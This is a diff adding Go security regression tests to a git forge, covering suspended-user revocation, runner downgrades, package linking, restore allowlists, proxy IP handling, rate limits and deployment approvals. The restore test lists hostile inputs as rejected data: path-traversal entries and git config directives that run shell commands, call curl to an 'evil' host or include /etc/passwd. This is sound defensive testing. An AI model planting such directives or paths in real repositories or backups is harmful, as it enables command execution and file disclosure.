@@ -8,6 +8,8 @@ import (
 	"crypto/ed25519"
 	"crypto/rand"
 	"errors"
+	"fmt"
+	"net/http/httptest"
 	"strings"
 	"testing"
 	"time"
@@ -543,5 +545,381 @@ func TestSecurityOIDCClaimsValidation(t *testing.T) {
 	}
 	if len(c.Audience) != 2 || c.AuthorizedParty != "" {
 		t.Fatalf("unexpected aud/azp: %+v", c)
+	}
+}
+
+func TestSecurityExternalIdentityReturnsSuspendedAndRevokesAccess(t *testing.T) {
+	t.Parallel()
+
+	f, admin, bob := newSecTestForge(t)
+	ctx := context.Background()
+	if _, err := f.Store.LinkExternalIdentity(ctx, bob.ID, "ldap", "uid=bob,ou=people,dc=example,dc=com", "bob@example.com"); err != nil {
+		t.Fatal(err)
+	}
+	r, err := f.CreateRepo(ctx, admin, admin.Name, "priv", "", true)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SetCollaborator(ctx, admin, r, bob.Name, "write"); err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SuspendUser(ctx, admin, bob, true); err != nil {
+		t.Fatal(err)
+	}
+	// Regression CRIT-02: UserByExternalIdentity must populate u.Suspended=true.
+	_, extUser, err := f.Store.UserByExternalIdentity(ctx, "ldap", "uid=bob,ou=people,dc=example,dc=com")
+	if err != nil {
+		t.Fatalf("UserByExternalIdentity: %v", err)
+	}
+	if !extUser.Suspended {
+		t.Fatal("SECURITY FAILURE: UserByExternalIdentity returned Suspended=false for suspended user")
+	}
+	// Defense-in-depth: Store.AccessLevel, trusted(), CreateToken, ResetMFA must all refuse suspended user.
+	if lvl := f.Store.AccessLevel(ctx, extUser, r); lvl != store.AccessNone {
+		t.Fatalf("AccessLevel for suspended user = %v, want AccessNone", lvl)
+	}
+	if f.trusted(ctx, bob.ID, r) {
+		t.Fatal("trusted() returned true for suspended user")
+	}
+	if _, err := f.CreateToken(ctx, extUser, TokenSpec{Name: "t"}); !errors.Is(err, ErrForbidden) {
+		t.Fatalf("CreateToken for suspended user = %v, want ErrForbidden", err)
+	}
+	// ResetMFA must reject token-authenticated callers (actor.Grant != nil).
+	tokAdmin := *admin
+	tokAdmin.Grant = &store.Grant{Scopes: map[string]store.Access{store.ScopeSite: store.AccessAdmin}}
+	if err := f.ResetMFA(ctx, &tokAdmin, bob); !errors.Is(err, ErrForbidden) {
+		t.Fatalf("ResetMFA with token grant = %v, want ErrForbidden", err)
+	}
+}
+
+func TestSecurityRunnerSeenMetaStickyHighRiskExecutorAndLabels(t *testing.T) {
+	t.Parallel()
+
+	f, _, _ := newSecTestForge(t)
+	ctx := context.Background()
+	tok, err := f.Store.CreateRunner(ctx, "host-runner", nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	rn, err := f.Store.RunnerByToken(ctx, tok)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// First check-in reports shell executor & docker-socket label.
+	f.Store.RunnerSeenMeta(ctx, rn.ID, store.RunnerMeta{
+		Version:  "1.0",
+		Labels:   []string{"linux", "shell", "docker-socket"},
+		Executor: "shell",
+	})
+	// Compromised runner attempts to downgrade to docker & drop high-risk labels.
+	f.Store.RunnerSeenMeta(ctx, rn.ID, store.RunnerMeta{
+		Version:  "1.0",
+		Labels:   []string{"linux", "amd64"},
+		Executor: "docker",
+	})
+	after, err := f.Store.RunnerByID(ctx, rn.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !strings.EqualFold(after.Executor, "shell") {
+		t.Fatalf("SECURITY FAILURE: RunnerSeenMeta allowed executor downgrade to %q", after.Executor)
+	}
+	if !runnerNeedsRepos(after) {
+		t.Fatalf("SECURITY FAILURE: runnerNeedsRepos became false after label downgrade: %+v", after)
+	}
+	// Without repo allowlist, claim must still fail closed!
+	if _, err := f.ClaimJob(ctx, rn.ID, []string{"linux", "amd64"}); err == nil {
+		t.Fatal("SECURITY FAILURE: downgraded shell runner claimed without repo allowlist")
+	}
+}
+
+func TestSecurityAutoLinkOCIContainerRequiresAdminAndHidesPrivateRepos(t *testing.T) {
+	t.Parallel()
+
+	f, admin, bob := newSecTestForge(t)
+	ctx := context.Background()
+	org, err := f.CreateOrg(ctx, admin, "acme")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SetOrgMember(ctx, admin, org, bob.Name, "member"); err != nil {
+		t.Fatal(err)
+	}
+	pubRepo, err := f.CreateRepo(ctx, admin, org.Name, "open-docs", "", false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	privRepo, err := f.CreateRepo(ctx, admin, org.Name, "secret-core", "", true)
+	if err != nil {
+		t.Fatal(err)
+	}
+	pkg, err := f.Store.EnsurePackageWithRepo(ctx, org.ID, store.PkgContainer, "internal-svc", 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// 1. Org member (AccessWrite, NOT AccessAdmin) must NOT be able to auto-link
+	// an unlinked org container package to a public org repo.
+	if linked := f.AutoLinkOCIContainer(ctx, PkgActor{User: bob}, org, pkg, f.Cfg.HTTP.PublicURL+"/"+pubRepo.FullName()); linked != nil {
+		t.Fatalf("SECURITY FAILURE: org member auto-linked private package to %s", linked.FullName())
+	}
+	// 2. packages:write-only token of org owner must NOT auto-link either (lacks admin scope).
+	pkgTokAdmin := *admin
+	pkgTokAdmin.Grant = &store.Grant{Scopes: map[string]store.Access{store.ScopePackages: store.AccessWrite}}
+	if linked := f.AutoLinkOCIContainer(ctx, PkgActor{User: &pkgTokAdmin}, org, pkg, f.Cfg.HTTP.PublicURL+"/"+pubRepo.FullName()); linked != nil {
+		t.Fatalf("SECURITY FAILURE: packages:write token auto-linked private package to %s", linked.FullName())
+	}
+	// 3. Spoofed extraHost must NOT match when PublicURL is configured.
+	if linked := f.AutoLinkOCIContainer(ctx, PkgActor{User: admin}, org, pkg, "https://evil.example/"+pubRepo.FullName(), "evil.example"); linked != nil {
+		t.Fatalf("SECURITY FAILURE: spoofed Host header bypassed PublicURL check: %s", linked.FullName())
+	}
+	// 4. LinkPackageRepo must return ErrNotFound (not ErrForbidden) for a private
+	// repo the caller cannot read, avoiding repo-name existence oracles.
+	outsider, err := f.Store.CreateUser(ctx, "outsider", false, false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SetCollaborator(ctx, admin, pubRepo, outsider.Name, "admin"); err != nil {
+		t.Fatal(err)
+	}
+	pubPkg, err := f.Store.EnsurePackageWithRepo(ctx, org.ID, store.PkgContainer, "open-docs", pubRepo.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := f.LinkPackageRepo(ctx, outsider, org, pubPkg, privRepo.Name); !errors.Is(err, store.ErrNotFound) {
+		t.Fatalf("LinkPackageRepo on unreadable private repo = %v, want ErrNotFound", err)
+	}
+}
+
+func TestSecurityRestoreAllowlistBlocksTraversalHooksAndEvilGitConfig(t *testing.T) {
+	t.Parallel()
+
+	// Internal ".." traversal must be rejected even when starting with allowed prefix.
+	for _, bad := range []string{
+		"repos/../secret.key",
+		"repos/../pushes/evil.json",
+		"repos/a/b.git/hooks/pre-receive",
+		"repos/a/b.git/objects/info/alternates",
+		"../secret.key",
+	} {
+		if allowedRestoreEntry(bad, true) {
+			t.Errorf("allowedRestoreEntry accepted dangerous path %q", bad)
+		}
+	}
+	// mirrors_known_hosts (created by SSH mirrors) MUST be restorable!
+	if !allowedRestoreEntry("mirrors_known_hosts", false) {
+		t.Fatal("allowedRestoreEntry rejected mirrors_known_hosts (breaks SSH-mirror backups)")
+	}
+	// Dangerous bare-repo git config directives must be rejected on restore.
+	for _, cfg := range []string{
+		"[core]\n\tfsmonitor = /bin/sh -c pwn\n",
+		"[core]\n\tsshCommand = curl http://evil\n",
+		"[core]\n\talternateRefsCommand = id\n",
+		"[include]\n\tpath = /etc/passwd\n",
+		"[diff \"evil\"]\n\ttextconv = id\n",
+	} {
+		if err := validateRestoredGitConfig([]byte(cfg)); err == nil {
+			t.Errorf("validateRestoredGitConfig accepted dangerous config:\n%s", cfg)
+		}
+	}
+	// Normal bare-repo git config must pass.
+	good := "[core]\n\trepositoryformatversion = 0\n\tfilemode = true\n\tbare = true\n"
+	if err := validateRestoredGitConfig([]byte(good)); err != nil {
+		t.Fatalf("validateRestoredGitConfig rejected valid bare config: %v", err)
+	}
+}
+
+func TestSecurityTrustedProxyRequestIPIPv6AndIsolatedUserRateLimits(t *testing.T) {
+	t.Parallel()
+
+	f, _, _ := newSecTestForge(t)
+	f.Cfg.HTTP.TrustedProxies = []string{"127.0.0.1/32", "10.0.0.0/8"}
+
+	// Spoofed X-Forwarded-For from an untrusted peer is ignored.
+	rUntrusted := httptest.NewRequest("POST", "/-/login", nil)
+	rUntrusted.RemoteAddr = "198.51.100.7:1234"
+	rUntrusted.Header.Set("X-Forwarded-For", "1.2.3.4")
+	if got := f.RequestIP(rUntrusted); got != "198.51.100.7" {
+		t.Fatalf("RequestIP trusted spoofed XFF from untrusted peer: %q", got)
+	}
+
+	// Rightmost untrusted IP is extracted when peer is a trusted proxy.
+	rTrusted := httptest.NewRequest("POST", "/-/login", nil)
+	rTrusted.RemoteAddr = "127.0.0.1:4321"
+	rTrusted.Header.Set("X-Forwarded-For", "8.8.8.8, 203.0.113.42, 10.1.2.3")
+	if got := f.RequestIP(rTrusted); got != "203.0.113.42" {
+		t.Fatalf("RequestIP from trusted proxy = %q, want 203.0.113.42", got)
+	}
+
+	// IPv6 /64 rotation must share the same rate-limit bucket.
+	allowed := 0
+	for i := range 30 {
+		ip := fmt.Sprintf("2001:db8:abcd:1234::%x", i+1)
+		if f.AllowAuthRequest("login-ip", ip) {
+			allowed++
+		}
+	}
+	if allowed != 20 {
+		t.Fatalf("IPv6 /64 rotation allowed = %d, want 20", allowed)
+	}
+	if f.SecurityMetrics().RateLimitHits["login-ip"] == 0 {
+		t.Fatal("expected RateLimitHits[login-ip] > 0")
+	}
+
+	// Exhausting a per-user bucket must survive an IP bucket flood (isolated maps).
+	for range 12 {
+		f.AllowAuthRequest("ldap-user", "alice")
+	}
+	if f.AllowAuthRequest("ldap-user", "alice") {
+		t.Fatal("expected ldap-user:alice to be rate limited")
+	}
+	for i := range maxIPRateBuckets + 50 {
+		f.AllowAuthRequest("login-ip", fmt.Sprintf("192.0.2.%d:%d", i%250, i))
+	}
+	if f.AllowAuthRequest("ldap-user", "alice") {
+		t.Fatal("SECURITY FAILURE: IP flood evicted per-user ldap-user bucket!")
+	}
+}
+
+func TestSecurityMultiApproverDeploymentRevocationAndSuspendedApprover(t *testing.T) {
+	t.Parallel()
+
+	f, admin, bob := newSecTestForge(t)
+	ctx := context.Background()
+	carol, err := f.Store.CreateUser(ctx, "carol", false, false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	r, err := f.CreateRepo(ctx, admin, admin.Name, "deploy-app", "", false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SetCollaborator(ctx, admin, r, bob.Name, "write"); err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SetCollaborator(ctx, admin, r, carol.Name, "write"); err != nil {
+		t.Fatal(err)
+	}
+	env, err := f.SetEnvironment(ctx, admin, r, store.Environment{
+		Name:              "prod",
+		Approvers:         []string{bob.Name, carol.Name},
+		RequiredApprovals: 2,
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SetEnvironmentSecret(ctx, admin, r, env.Name, "PROD_KEY", "top-secret"); err != nil {
+		t.Fatal(err)
+	}
+	// Reload env to pick up incremented revision after secret set.
+	env, err = f.Store.Environment(ctx, r.ID, env.Name)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Create a run & job in StatusReview with approved_sha matching run.SHA.
+	run, err := f.Store.CreateRun(ctx, &store.Run{
+		RepoID: r.ID, Pipeline: "deploy", Trigger: "push", Ref: "refs/heads/main",
+		SHA: "1111111111111111111111111111111111111111", Protected: true,
+	}, admin.ID, []store.NewJob{{
+		Key: "deploy", Name: "deploy", Environment: "prod", Blocked: true,
+		Spec: `{"key":"deploy","name":"deploy","image":"alpine","environment":"prod","secrets":["PROD_KEY"]}`,
+	}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	jobs, _ := f.Store.Jobs(ctx, run.ID)
+	j := jobs[0]
+	if ok, err := f.Store.StageDeployment(ctx, j, env, run.SHA, store.StatusReview, nil); err != nil || !ok {
+		t.Fatalf("StageDeployment: ok=%v err=%v", ok, err)
+	}
+	// Bob approves first, Carol approves second -> job transitions to queued.
+	if err := f.Store.ApproveDeployment(ctx, run, j.ID, env, bob); err != nil {
+		t.Fatal(err)
+	}
+	if err := f.Store.ApproveDeployment(ctx, run, j.ID, env, carol); err != nil {
+		t.Fatal(err)
+	}
+	tok, _ := f.Store.CreateRunner(ctx, "prod-r", []string{"linux"})
+	rn, _ := f.Store.RunnerByToken(ctx, tok)
+	claimed, err := f.CI.Assign(ctx, rn.ID, j.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Now suspend Approver #1 (bob) BEFORE AssignmentSecrets runs; Carol (#2,
+	// stored in jobs.approver_id) is still active. AssignmentSecrets MUST fail!
+	if err := f.SuspendUser(ctx, admin, bob, true); err != nil {
+		t.Fatal(err)
+	}
+	spec := ci.JobSpec{Key: "deploy", Name: "deploy", Environment: "prod", Secrets: []string{"PROD_KEY"}}
+	if _, err := f.AssignmentSecrets(ctx, r, run, claimed, spec); err == nil {
+		t.Fatal("SECURITY FAILURE: AssignmentSecrets released prod secrets despite Approver #1 being suspended!")
+	}
+}
+
+func TestSecurityOpenPRReadOnlySameRepoRejectedAndVisibleForkOf(t *testing.T) {
+	t.Parallel()
+
+	f, admin, bob := newSecTestForge(t)
+	ctx := context.Background()
+	r, err := f.CreateRepo(ctx, admin, admin.Name, "pub", "", false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Read-only user bob cannot open a same-repo PR (head.ID == base.ID) on admin/pub.
+	if _, err := f.OpenPR(ctx, bob, r, "main", r, "wip", "hi", ""); !errors.Is(err, ErrForbidden) {
+		t.Fatalf("read-only user same-repo OpenPR = %v, want ErrForbidden", err)
+	}
+
+	// VisibleForkOf must hide private parent repo name from unauthorized viewers.
+	priv, err := f.CreateRepo(ctx, admin, admin.Name, "secret-parent", "", true)
+	if err != nil {
+		t.Fatal(err)
+	}
+	fakeFork := &store.Repo{ID: 999, ForkOf: priv.ID, ForkOfName: priv.FullName(), Private: false}
+	if got := f.VisibleForkOf(ctx, bob, fakeFork); got != "" {
+		t.Fatalf("VisibleForkOf leaked private parent %q to unauthorized user", got)
+	}
+	if got := f.VisibleForkOf(ctx, admin, fakeFork); got != priv.FullName() {
+		t.Fatalf("VisibleForkOf hid parent from authorized owner: got %q", got)
+	}
+}
+
+func TestSecurityLastActiveAdminProtectedWhenOtherAdminSuspended(t *testing.T) {
+	t.Parallel()
+
+	f, admin1, admin2 := newSecTestForge(t)
+	ctx := context.Background()
+	if err := f.SetAdmin(ctx, admin1, admin2, true); err != nil {
+		t.Fatal(err)
+	}
+	if err := f.SuspendUser(ctx, admin1, admin2, true); err != nil {
+		t.Fatal(err)
+	}
+	// Attempting to demote the only remaining ACTIVE site admin must fail!
+	if err := f.Store.SetAdmin(ctx, admin1.ID, false); err == nil {
+		t.Fatal("Store.SetAdmin allowed demoting last active admin while the only other admin is suspended")
+	}
+}
+
+func TestSecurityOCIUploadSessionCapAndQuotaEnforced(t *testing.T) {
+	t.Parallel()
+
+	f, admin, _ := newSecTestForge(t)
+	ctx := context.Background()
+	f.Cfg.Packages.MaxOwnerBytes = 1024 // 1 KiB owner quota
+	pkg, err := f.Store.EnsurePackageWithRepo(ctx, admin.ID, store.PkgContainer, "app", 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	id, err := f.StartUpload(ctx, pkg)
+	if err != nil {
+		t.Fatal(err)
+	}
+	u, err := f.Store.UploadByID(ctx, id)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Appending 2 KiB (> 1 KiB owner quota) must fail immediately during PATCH!
+	if _, err := f.AppendUpload(ctx, u, bytes.NewReader(make([]byte, 2048))); !errors.Is(err, ErrPackageQuotaExceeded) {
+		t.Fatalf("AppendUpload exceeding owner quota = %v, want ErrPackageQuotaExceeded", err)
 	}
 }
